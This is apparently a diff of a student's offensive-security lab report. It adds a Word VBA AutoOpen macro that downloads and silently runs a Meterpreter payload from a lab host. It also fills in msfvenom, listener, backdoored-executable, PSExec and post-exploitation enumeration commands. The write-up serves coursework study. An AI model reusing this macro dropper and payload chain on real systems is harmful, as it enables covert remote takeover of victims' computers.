@@ -7,13 +7,13 @@ Document your environment before starting the tasks (Windows 10 VM on Proxmox, c
 ```bash
 ping -c 4 10.0.17.53
 ```
-
+ 
 <img width="413" height="98" alt="image" src="https://github.com/user-attachments/assets/c80377bf-30fc-4707-9a73-cb8ec5970d48" />
 
 ```bash
 msfconsole -v
 ```
-
+ 
 <img width="193" height="43" alt="image" src="https://github.com/user-attachments/assets/e9773b88-c2f2-4b3f-b3ed-3a96d5211d16" />
 
 Confirm Microsoft Word was installed successfully on the Windows 10 host as champuser.
@@ -48,10 +48,10 @@ Sub AutoOpen()
     
     ' --- CONFIGURATION ---
     ' REPLACE THIS WITH YOUR ACTUAL IP ADDRESS AND RAT NAME
-    strURL = "http://YOUR_ACTUAL_IP:PORT/RAT.exe"
+    strURL = "http://10.0.17.37:8000/RAT.exe"
     strPath = Environ("USERPROFILE") & "\Documents\launcher.exe"
     ' ---------------------
-
+ 
     ' 1. Validate URL
     If InStr(strURL, "YOUR_ACTUAL_IP") > 0 Then
         MsgBox "ERROR: You must replace YOUR_ACTUAL_IP with your real IP address.", vbCritical
@@ -91,33 +91,37 @@ Sub AutoOpen()
     objShell.Run "cmd /c """ & strPath & """", 0, False
     
     Exit Sub
-
+ 
 ErrHandler:
     MsgBox "ERROR " & Err.Number & ": " & Err.Description, vbCritical
 End Sub
 ```
-<img width="" height="" alt="image" src="" />
->TODO: caption (VBA editor with your macro code pasted — required deliverable #1)
+ 
+<img width="502" height="402" alt="image" src="https://github.com/user-attachments/assets/092a38d1-57c7-48ad-b12b-9eb8bfc985e2" />
+**Video (required deliverable #1 — VBA editor with your macro code being pasted):**
+<!-- paste video embed/link here -->
  
 ### Generate the payload and serve it over HTTP
  
 ```bash
-msfvenom -p windows/meterpreter/reverse_tcp LHOST=<ATTACK_VM_IP> LPORT=<PORT> -f exe -o RAT.exe
-python3 -m http.server <PORT> --directory <DIRECTORY_CONTAINING_RAT.exe>
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<10.0.17.53> LPORT=<6000> -f exe -o RAT.exe
+python3 -m http.server 8000 
 ```
-<img width="" height="" alt="image" src="" />
+ 
+<img width="434" height="239" alt="image" src="https://github.com/user-attachments/assets/5c9bb1c4-1c57-43be-9a6d-dfeb90e81599" />
+<img width="292" height="92" alt="image" src="https://github.com/user-attachments/assets/30de31e5-d382-4103-b089-93db42d52ae2" />
 ### Set up the Metasploit listener
  
 ```bash
 msfconsole
 use exploit/multi/handler
 set PAYLOAD windows/meterpreter/reverse_tcp
-set LHOST <ATTACK_VM_IP>
-set LPORT <PORT>
+set LHOST 10.0.17.37
+set LPORT 6000
 run
 ```
-<img width="" height="" alt="image" src="" />
-### Execute the macro and verify the download
+ 
+<img width="410" height="118" alt="image" src="https://github.com/user-attachments/assets/b10c2871-6bea-4d81-acae-f5647c9f9f37" />
  
 Click the Play button in the VBA editor to run `AutoOpen`.
  
@@ -127,6 +131,8 @@ Click the Play button in the VBA editor to run `AutoOpen`.
 ```
 <img width="" height="" alt="image" src="" />
 >TODO: caption (macro executing and the download occurring — required deliverable #2)
+**Video (required deliverable #2 — macro executing and the download occurring):**
+<!-- paste video embed/link here -->
  
 ### Verify the Meterpreter session
  
@@ -136,6 +142,8 @@ sessions -i <SESSION_ID>
 ```
 <img width="" height="" alt="image" src="" />
 >TODO: caption (Meterpreter session established — required deliverable #3)
+**Video (required deliverable #3 — Meterpreter session being established in Metasploit):**
+<!-- paste video embed/link here -->
  
 ### Explanation: How this macro achieves code execution
  
@@ -182,6 +190,8 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST=<ATTACK_VM_IP> LPORT=<PORT> \
 <img width="" height="" alt="image" src="" />
 >TODO: caption (msfvenom commands used to embed the payload — required deliverable #1)
 >(`-x` specifies the legitimate template exe, `-k` keeps its original functionality intact by running the payload in a separate thread)
+**Video (required deliverable #1 — the Metasploit commands used to embed the payload):**
+<!-- paste video embed/link here -->
  
 ### Set up the Metasploit listener
  
@@ -203,6 +213,8 @@ getuid
 ```
 <img width="" height="" alt="image" src="" />
 >TODO: caption (Meterpreter session established when executing the backdoored program — required deliverable #2)
+**Video (required deliverable #2 — the Meterpreter session being established when executing the backdoored program):**
+<!-- paste video embed/link here -->
  
 ### Verify original functionality still works
  
@@ -210,6 +222,8 @@ Demonstrate the backdoored application still performs its normal function (e.g.,
  
 <img width="" height="" alt="image" src="" />
 >TODO: caption (original program still functions correctly — required deliverable #3)
+**Video (required deliverable #3 — the original program still functions correctly):**
+<!-- paste video embed/link here -->
  
 ### Explanation: How this technique achieves persistence and evasion
  
@@ -282,6 +296,8 @@ getuid
 ```
 <img width="" height="" alt="image" src="" />
 >TODO: caption (PSExec module execution establishing the session — required video deliverable)
+**Video (required deliverable — PSExec module execution establishing the session):**
+<!-- paste video embed/link here -->
  
 ### Enumeration Commands (document each of the 9 below)
  
@@ -293,6 +309,8 @@ ipconfig
 ```
 <img width="" height="" alt="image" src="" />
 This reveals the host's internal network configuration — IP address, subnet mask, default gateway, and DNS servers. It tells the attacker exactly which network segment the compromised host sits on and hints at what other internal IP ranges might be reachable for further lateral movement.
+**Video clip:**
+<!-- paste video embed/link here -->
  
 #### 2. sysinfo
 ```
@@ -300,6 +318,8 @@ sysinfo
 ```
 <img width="" height="" alt="image" src="" />
 This reveals the OS name, build/version, architecture, and whether the host is domain-joined or standalone (workgroup). Knowing the patch level helps the attacker pick working exploits, and domain membership signals whether compromising this one host could be a stepping stone into a broader Active Directory environment.
+**Video clip:**
+<!-- paste video embed/link here -->
  
 #### 3. ps
 ```
@@ -307,6 +327,8 @@ ps
 ```
 <img width="" height="" alt="image" src="" />
 This lists all running processes, which lets the attacker identify installed security software (AV/EDR) they need to evade, spot other logged-in users' processes, and find applications (browsers, credential managers, remote-access tools) that might be worth targeting next.
+**Video clip:**
+<!-- paste video embed/link here -->
  
 #### 4. netstat -an
 ```
@@ -314,6 +336,8 @@ netstat -an
 ```
 <img width="" height="" alt="image" src="" />
 This shows all active and listening network connections on the host. It reveals other systems this machine regularly talks to (potential pivot targets) and any locally listening services that could be exploited or that indicate internal infrastructure (databases, file shares, management interfaces).
+**Video clip:**
+<!-- paste video embed/link here -->
  
 #### 5. arp -a
 ```
@@ -321,6 +345,8 @@ arp -a
 ```
 <img width="" height="" alt="image" src="" />
 This lists the host's ARP cache — other devices on the same local subnet it has recently communicated with. It's a fast way to map nearby live hosts on the local network segment without generating a full port scan, which is quieter and less likely to trigger IDS alerts.
+**Video clip:**
+<!-- paste video embed/link here -->
  
 #### 6. route (or: `route print` in a shell)
 ```
@@ -328,6 +354,8 @@ route
 ```
 <img width="" height="" alt="image" src="" />
 This shows the host's routing table, revealing additional network segments it can reach beyond its immediate subnet (VPN routes, secondary NICs, static routes to other VLANs). That's directly useful for planning where to pivot to next.
+**Video clip:**
+<!-- paste video embed/link here -->
  
 #### 7. getprivs
 ```
@@ -335,6 +363,8 @@ getprivs
 ```
 <img width="" height="" alt="image" src="" />
 This lists the Windows privileges available to the current token (e.g., `SeDebugPrivilege`, `SeImpersonatePrivilege`). It tells the attacker whether the compromised account has enough rights to escalate privileges or perform sensitive actions without needing a separate privilege-escalation exploit.
+**Video clip:**
+<!-- paste video embed/link here -->
  
 #### 8. run post/windows/gather/enum_logged_on_users
 ```
@@ -342,6 +372,8 @@ run post/windows/gather/enum_logged_on_users
 ```
 <img width="" height="" alt="image" src="" />
 This enumerates which user accounts are currently or recently logged onto the host. It helps the attacker identify higher-value targets (e.g., an admin account with an active session) worth targeting for credential theft or impersonation.
+**Video clip:**
+<!-- paste video embed/link here -->
  
 #### 9. run post/windows/gather/enum_applications
 ```
@@ -349,6 +381,8 @@ run post/windows/gather/enum_applications
 ```
 <img width="" height="" alt="image" src="" />
 This lists installed applications on the host. It can reveal outdated or vulnerable software worth exploiting, remote-access or admin tools already present that the attacker could reuse ("living off the land"), and general clues about the host's role in the environment (e.g., database client software suggesting it talks to a backend server).
+**Video clip:**
+<!-- paste video embed/link here -->
  
 ### Screenshare Module
  
@@ -359,6 +393,8 @@ run
 ```
 <img width="" height="" alt="image" src="" />
 >TODO: caption (screenshare module showing the Windows 10 desktop — required video deliverable)
+**Video (required deliverable — screenshare module showing the Windows 10 desktop):**
+<!-- paste video embed/link here -->
  
 ### Questions to Answer
  
@@ -404,6 +440,8 @@ xfreerdp3 /u:champuser /p:<CHAMPUSER_PASSWORD> /v:<WINDOWS_10_VM_IP> /cert:ignor
 ```
 <img width="" height="" alt="image" src="" />
 >TODO: caption (RDP client connection command through to desktop appearing — required video deliverable)
+**Video (required deliverable — RDP client connection command from the attack VM through to the desktop appearing, with a brief exploration of the remote desktop to prove interactive access):**
+<!-- paste video embed/link here -->
  
 ### Explore the remote desktop to confirm interactive access
  
@@ -432,3 +470,4 @@ Once an attacker has valid credentials — whether from phishing, credential dum
    TODO
 2. What did you like the least about this exercise?
    TODO
+ 
